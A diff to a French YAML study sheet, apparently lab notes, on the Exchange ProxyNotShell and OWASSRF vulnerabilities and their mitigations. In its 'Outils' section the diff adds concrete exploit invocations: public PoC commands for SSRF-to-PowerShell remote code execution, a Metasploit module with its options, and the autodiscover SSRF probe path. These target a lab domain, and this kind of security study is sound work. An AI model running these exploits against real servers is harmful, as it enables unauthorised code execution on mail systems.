@@ -36,5 +36,6 @@ sections:
       - "**Parade** : correctifs de novembre 2022, règles de réécriture d'URL en attendant, ECP/OWA non exposés à Internet."
   - titre: Outils
     points:
-      - "PoC publics ProxyNotShell / OWASSRF, webshell en `.aspx` déposé via la SSRF."
-      - "Vérification d'exposition : page `/owa/` accessible depuis Internet = à surveiller."
+
+      - "`python poc_aug3.py exchange01.domaine.lab utilisateur motdepasse 'whoami'` (testanull/ProxyNotShell-PoC) — SSRF autodiscover (CVE-2022-41040) puis RCE PowerShell (41082) ; OWASSRF : `python poc.py -H https://exchange01.domaine.lab -u utilisateur -p motdepasse -c cmd.txt` (balki97)."
+      - "Metasploit `exploit/windows/http/exchange_proxynotshell_rce` (`USERNAME`, `PASSWORD`, `DOMAIN`, `EemsBypass`) ; exposition : `/autodiscover/autodiscover.json?@foo.com/mapi/nspi/?&Email=autodiscover/autodiscover.json%3f@foo.com` qui répond 200."
